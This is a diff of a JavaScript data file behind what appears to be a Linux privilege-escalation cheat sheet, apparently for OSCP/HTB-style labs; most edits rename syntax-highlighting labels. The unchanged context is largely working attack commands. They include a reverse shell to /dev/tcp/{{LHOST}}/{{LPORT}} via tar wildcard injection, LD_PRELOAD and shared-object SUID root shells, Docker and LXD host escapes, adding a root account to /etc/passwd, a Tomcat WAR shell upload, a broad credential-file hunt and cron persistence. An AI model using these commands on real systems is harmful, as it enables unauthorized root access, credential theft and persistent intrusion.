@@ -21,7 +21,7 @@ cat /etc/passwd
 # 4. Show the groups of all regular users (UID >= 1000)
 for user in $(cat /etc/passwd | awk -F: '$3 >= 1000 {print $1}'); do echo "### Groups for $user ###"; groups $user; done
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Network information",
@@ -29,7 +29,6 @@ for user in $(cat /etc/passwd | awk -F: '$3 >= 1000 {print $1}'); do echo "### G
                 code: `# 1. Interfaces & IP addresses (multiple NICs = pivot opportunity)
 ifconfig
 ip a
-ipa
 
 # 2. Routing table (reachable subnets)
 ip route
@@ -44,7 +43,7 @@ ss -tulpen
 
 # 5. Saved iptables firewall rules
 cat /etc/iptables/rules.v4`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Kernel & OS Information",
@@ -60,7 +59,7 @@ cat /etc/os-release
 
 # 4. CPU architecture (32/64-bit) - compile exploits to match
 lscpu`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Process enumeration",
@@ -83,7 +82,7 @@ watch -n 1 "ps aux | grep root"
 
 # - Relative paths (cd /writable/dir && ./run)? Plant a file
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Essential enumeration scripts",
@@ -107,7 +106,7 @@ watch -n 1 "ps aux | grep root"
 # Tip: save the output for later review
 ./script | tee output.txt
 `,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Advanced Process Monitoring",
@@ -120,7 +119,7 @@ inotifywait -m -r /etc /var/www /opt 2>/dev/null
 
 # 3. Watch for new listening ports
 watch -n 1 "netstat -tulpn | grep LISTEN"`,
-                code_language: bash,
+                code_language: synt_bash,
             },
         ]
     },
@@ -140,7 +139,7 @@ find ./ -type d -name .git 2>/dev/null -printf '.git directory found in "%h"\\\\
 # 2. Find files that often hold secrets (keys, configs, vaults, backups)
 find / \\( -path '/snap' -o -path '/snap/*' -o -path '/usr/bin' -o -path '/usr/bin/*' -o -path '/usr/lib' -o -path '/usr/lib/*' -o -path '/usr/share/ca-certificates' -o -path '/usr/share/ca-certificates/*' -o -path '/etc/ssl' -o -path '/etc/ssl/*' -o -path '/boot' -o -path '/boot/*' \\) -prune -o \\( -type f -o -type l \\) \\( -iname 'id_rsa' -o -iname 'id_dsa' -o -iname 'id_ecdsa' -o -iname 'id_ed25519' -o -iname '*.ppk' -o -iname 'authorized_keys' -o -iname 'known_hosts' -o -iname '*.pem' -o -iname '*.key' -o -iname '*.pfx' -o -iname '*.p12' -o -iname '*.pkcs12' -o -iname '*.jks' -o -iname '*.keystore' -o -iname '*.crt' -o -iname '*.kdbx' -o -iname '*.kdb' -o -iname '*.psafe3' -o -iname '*.agilekeychain' -o -iname '.env' -o -iname '.env.*' -o -iname '*.env' -o -iname 'wp-config.php' -o -iname 'config.php' -o -iname 'settings.py' -o -iname 'local_settings.py' -o -iname 'web.config' -o -iname 'application*.properties' -o -iname 'application*.yml' -o -iname 'secrets*.y*ml' -o -iname 'credentials*.y*ml' -o -iname '.netrc' -o -iname '.pgpass' -o -iname '.my.cnf' -o -iname '.git-credentials' -o -iname '.npmrc' -o -iname '.pypirc' -o -iname '.dockercfg' -o -iname 'config.json' -o -iname 'credentials' -o -iname 'kubeconfig' -o -iname '*.kubeconfig' -o -iname '.boto' -o -iname '*.ovpn' -o -iname '*.rdp' -o -iname '*.tfstate' -o -iname '*.tfstate.backup' -o -iname '*.tfvars' -o -iname 'vault-*' -o -iname '*history' -o -iname '.*_history' -o -iname 'shadow' -o -iname 'passwd' -o -iname '.htpasswd' -o -iname 'htpasswd' -o -iname '*.bak' -o -iname '*.old' -o -iname '*.orig' -o -iname '*.backup' -o -iname '*.sql' -o -iname '*.sqlite' -o -iname '*.sqlite3' -o -iname '*.db' -o -iname '*.dump' \\) -printf '%p\\n' 2>/dev/null
 `,
-                code_language: "bash",
+                code_language: synt_bash,
             },
             {
                 title: "File & Directory Enumeration",
@@ -150,7 +149,7 @@ printf '\\033[1m===== Files & Directories =====\\033[0m\\n'; { awk -F: '{print $
 
 # 2. List mounts without virtual filesystems (look for unusual ones)
 df -h | grep -v "tmpfs\\|proc\\|sysfs\\|devtmpfs\\|cgroup"`,
-                code_language: bash,
+                code_language: synt_bash,
             },
             {
                 title: "Mail Content",
@@ -159,7 +158,7 @@ df -h | grep -v "tmpfs\\|proc\\|sysfs\\|devtmpfs\\|cgroup"`,
 cat /var/mail/$(whoami)
 cat /var/spool/mail/$(whoami)`,
                 code_language:
-                bash,
+                synt_bash,
             },
             {
                 title: "Unix sockets - find & read",
@@ -337,7 +336,7 @@ def parse_args(argv=None):
 
 if __name__ == "__main__":
     sys.exit(main(parse_args()))`,
-                code_language: "language-python",
+                code_language: synt_python,
             },
         ]
     },
@@ -356,7 +355,7 @@ cat /var/log/auth.log | grep sudo
 
 # 3. Sudo version - check for CVEs (e.g. CVE-2021-3156)
 sudo -V`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Abusing a sudo binary",
@@ -372,7 +371,7 @@ https://gtfobins.org/
 #   - Overwrite the binary
 #   - Write to its directory
 #   - Load a malicious config (e.g. needrestart loads a Perl config)`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "SUDO configuration analysis",
@@ -382,7 +381,7 @@ cat /etc/sudoers
 
 # 2. Custom rules in /etc/sudoers.d/
 find /etc/sudoers.d/ -type f -exec cat {} \\; 2>/dev/null`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "LD_PRELOAD Exploitation",
@@ -435,7 +434,7 @@ gcc -fPIC -shared -nostartfiles -o /tmp/preload.so /tmp/preload.c
 sudo LD_PRELOAD=/tmp/preload.so <allowed_command>
 /tmp/rootbash -p
 `,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
             ]
     },
@@ -458,7 +457,7 @@ find / -perm -2000 -type f -printf '%T+ %p\\n' 2>/dev/null | sort -r
 # 4. Find doas.conf - doas is a sudo alternative (who may run what)
 # Reference: https://exploit-notes.hdks.org/exploit/linux/privilege-escalation/doas/
 find / -iname doas.conf 2> /dev/null`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "File capabilities exploitation",
@@ -484,7 +483,7 @@ getcap -r / 2>/dev/null
 /usr/bin/perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash";'
 
 # Note: other binaries - check GTFOBins (Capabilities) or the binary's -h`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Shared object injection",
@@ -520,7 +519,7 @@ gcc -shared -fPIC -o /path/to/missing.so /tmp/evil.c
 
 # 4. Start the root shell
 /tmp/rootbash -p`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "One-liners to Hunt for Vulnerable SUID Binaries",
@@ -538,7 +537,7 @@ for suid in $(find / -type f -perm -4000 2>/dev/null); do strings $suid | grep -
 find / -type f -perm -4000
 
 # Note: run strings on custom ones - look for calls without a full path`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Environment Variable Exploitation",
@@ -572,13 +571,13 @@ chmod +x /tmp/program_name
 
 # 6. Start the root shell
 /tmp/rootbash -p`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Abusing Shell Features (Bash < 4.2-048) & Bash debugging mode",
                     description: "Hijack commands of a SUID binary via old bash features.",
                     code: ``,
-                    code_language: bash,
+                    code_language: synt_bash,
                     command_list: [
                         {
                             "description": "Exported function (Bash < 4.2-048)",
@@ -637,7 +636,7 @@ find /usr/lib/systemd/system -type f -name "*.timer" -ls 2>/dev/null
 
 # 6. Programs in /etc/crontab that are writable for you
 find $(cat /etc/crontab | grep -v "#" | grep -v "^$" | awk '{print $NF}' 2>/dev/null) -writable 2>/dev/null`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "File Overwrite Attack",
@@ -657,7 +656,7 @@ chmod +x /path/to/overwritable/script
 # 3. Wait for the cron job, then start the root shell
 /tmp/rootbash -p
 `,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "PATH Variable Attack",
@@ -676,23 +675,23 @@ chmod +x /path/to/overwritable/script
 # 1. Create the payload in the writable PATH dir (name it like the program)
 echo '#!/bin/bash
 cp /bin/bash /tmp/rootbash
-chmod +s /tmp/rootbash' > /home/user/overwrite
+chmod +s /tmp/rootbash' > /home/user/tar
 
 # 2. Make it executable
-chmod +x /home/user/overwrite
+chmod +x /home/user/tar
 
 # 3. Wait for the cron job, then start the root shell
 /tmp/rootbash -p
 # --- END --- #
 
 `,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Wildcard Injection Attack",
                     description: "Inject options via filenames when a root cron job uses a wildcard (e.g. tar *).",
                     code: ``,
-                    code_language: bash,
+                    code_language: synt_bash,
                     command_list: [
                         {
                             "description": "tar checkpoint - SUID bash",
@@ -722,7 +721,7 @@ touch /home/user/--checkpoint-action=exec=sh\\ runme.sh
                         {
                             "description": "tar checkpoint - reverse shell",
                             "command": `# 1. Reverse shell payload + checkpoint files (start a listener first)
-echo 'bash -i >& /dev/tcp/{{LHOST}}/{{RHOST}} 0>&1' > shell.sh
+echo 'bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1' > shell.sh
 chmod +x shell.sh
 touch "/home/user/--checkpoint-action=exec=sh shell.sh"
 touch /home/user/--checkpoint=1`
@@ -770,7 +769,7 @@ GIT_SSH_COMMAND='ssh -i git_rsa -p 43022' git push origin HEAD
 
 # 4. Wait for the cron job, then start the root shell
 /tmp/rootbash -p`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 }
             ]
     },
@@ -787,7 +786,7 @@ netstat -ntlp
 # 2. Alternative: all listening sockets
 netstat -ano | grep -i listen
 `,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Identifying Vulnerable Startup Scripts",
@@ -810,13 +809,13 @@ find / -perm -u+s -type f -exec ls -la {} \\; 2>/dev/null | grep -E "\\/etc\\/(i
 
 # 4. Service units that run as root
 grep -r "User=root\\|UID=0" /etc/systemd/system/ /usr/lib/systemd/system/ 2>/dev/null`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Script Modification Attack",
                     description: "Abuse a writable init script, profile script or systemd directory.",
                     code: ``,
-                    code_language: bash,
+                    code_language: synt_bash,
                     command_list: [
                         {
                             "description": "Writable init script",
@@ -878,7 +877,7 @@ lsof -u root | grep REG | grep -v "mem" | grep -v "txt" | grep -v "cwd" | grep -
 
 # 3. Writable files in your PATH directories
 for p in $(echo $PATH | tr ":" " "); do find $p -writable -type f 2>/dev/null; done`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
             ]
     },
@@ -903,7 +902,7 @@ find / -type f -maxdepth 5 -writable 2>/dev/null
 
 # 5. Last 10 created/modified directories in /etc
 find /etc -type d -printf '%T+ %p\\n' 2>/dev/null | sort -r | head -10`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
             ]
     },
@@ -935,7 +934,7 @@ for group in $(groups); do find / -type f -group $group -perm -u=x 2>/dev/null |
 # 5. Permissions of the account files
 stat /etc/passwd /etc/shadow /etc/group
 `,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Docker Group",
@@ -946,7 +945,7 @@ docker run -v /:/mnt -it alpine chroot /mnt sh
 
 # 2. Alternative: privileged container in the host PID namespace
 docker run -it --privileged --pid=host alpine nsenter -t 1 -m -u -n -i sh`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "LXD/LXC Group",
@@ -964,7 +963,7 @@ lxc config device add privesc mydevice disk source=/ path=/mnt/root recursive=tr
 lxc start privesc
 lxc exec privesc /bin/sh
 cd /mnt/root`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Disk/DiskAdmin Group",
@@ -984,7 +983,7 @@ debugfs: cd /root
 debugfs: ls
 debugfs: cat /root/.ssh/id_rsa
 debugfs: cat /etc/shadow`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Video Group",
@@ -996,7 +995,7 @@ cat /dev/fb0 > /tmp/screen.raw
 
 # 3. Screen resolution
 cat /sys/class/graphics/fb*/virtual_size`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "ADM Group",
@@ -1006,7 +1005,7 @@ find /var/log -type f -readable -exec grep -i -E "password|pass|pwd|user|login" 
 
 # 2. Sudo activity in the auth log
 grep -i "sudo" /var/log/auth.log`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Shadow Group",
@@ -1021,7 +1020,7 @@ openssl passwd -1 -salt xyz newpassword
 grep -q '^tempUserG:' /etc/passwd || echo "tempUserG:$(openssl passwd -1 DiffPword951):0:0::/root:/bin/bash" >> /etc/passwd
 
 # 3. Or add a user with that hash / replace root's hash`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
             ]
     },
@@ -1058,7 +1057,7 @@ mysql> exit
 
 # 6. Start the root shell
 /tmp/rootbash -p`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Apache Exploitation",
@@ -1076,7 +1075,7 @@ find /usr/lib/httpd -perm -u+s 2>/dev/null
 
 # 4. Grep the web root for credentials
 grep -r "password\\|user\\|pass" /var/www/ 2>/dev/null`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Tomcat Manager Exploitation",
@@ -1096,7 +1095,7 @@ curl -v -u 'tomcat:password' -T shell.war 'http://localhost:8080/manager/text/de
 
 # 5. Trigger the shell
 curl http://localhost:8080/shell/`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
             ]
     },
@@ -1116,7 +1115,7 @@ i686-linux-gnu-gcc uncompiled.c -o exploit -w -Wno-error -Wno-implicit-function-
 
 # 2b. 64-bit target
 gcc uncompiled.c -o exploit -w -Wno-error -Wno-implicit-function-declaration -Wno-int-conversion -static`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "NFS root squashing",
@@ -1192,7 +1191,7 @@ cp /shared/directory/passwd /etc/passwd
 
 # Note: 'not found' on an existing file = architecture mismatch (32 vs 64-bit)
 `,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
             ]
     },
@@ -1208,7 +1207,7 @@ find / \\( -iname "local.txt" -o -iname "proof.txt" \\) -exec sh -c 'echo -e "\\
 
 # 2. HTB flags: user.txt and root.txt
 find / \\( -iname "user.txt" -o -iname "root.txt" \\) -exec sh -c 'echo -e "\\n[+] $1"; cat "$1"' _ {} \\; 2>/dev/null`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 },
                 {
                     title: "Persistence",
@@ -1221,7 +1220,7 @@ grep -q '^tempUserG:' /etc/passwd || echo "tempUserG:$(openssl passwd -1 DiffPwo
 
 # 3. Remove the cron job (clean-up)
 crontab -l 2>/dev/null | grep -Fv "/dev/tcp/{{LHOST}}/{{LPORT}}" | crontab -`,
-                    code_language: bash,
+                    code_language: synt_bash,
                 }
             ]
     },
@@ -1231,5 +1230,5 @@ crontab -l 2>/dev/null | grep -Fv "/dev/tcp/{{LHOST}}/{{LPORT}}" | crontab -`,
 //     title: "",
 //     description: "",
 //     code: ``,
-//     code_language: bash,
+//     code_language: synt_bash,
 // },
